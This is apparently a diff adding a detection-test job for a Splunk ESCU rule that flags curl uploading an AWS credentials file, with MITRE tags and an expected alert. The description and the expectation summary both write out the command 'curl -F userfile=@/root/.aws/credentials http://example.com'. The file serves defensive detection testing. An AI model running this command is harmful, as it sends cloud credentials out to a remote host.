@@ -1,0 +1,23 @@
+type: job
+name: Linux Curl Upload File
+detection:
+  source: escu
+  name: "ESCU - Linux Curl Upload File - Rule"
+  id: c1de2d9a-0c02-4bb4-a49a-510c6e9cf2bf
+description: |
+  Validates detection of curl sending an AWS credentials or config file
+  with an upload option such as -F, -T or --data. Sysmon for Linux EID 1
+  (Process Create) records bash starting
+  curl -F userfile=@/root/.aws/credentials http://example.com.
+mitre:
+  tactics: [command-and-control]
+  techniques: [T1105]
+
+workloads:
+  - scenario: scenarios/linux/sysmon/process-create/curl-form-upload-aws-credentials
+    expectation:
+      expected: alert
+      summary: "bash starts curl -F userfile=@/root/.aws/credentials http://example.com"
+      mitre:
+        tactics: [exfiltration]
+        techniques: [T1048.003]
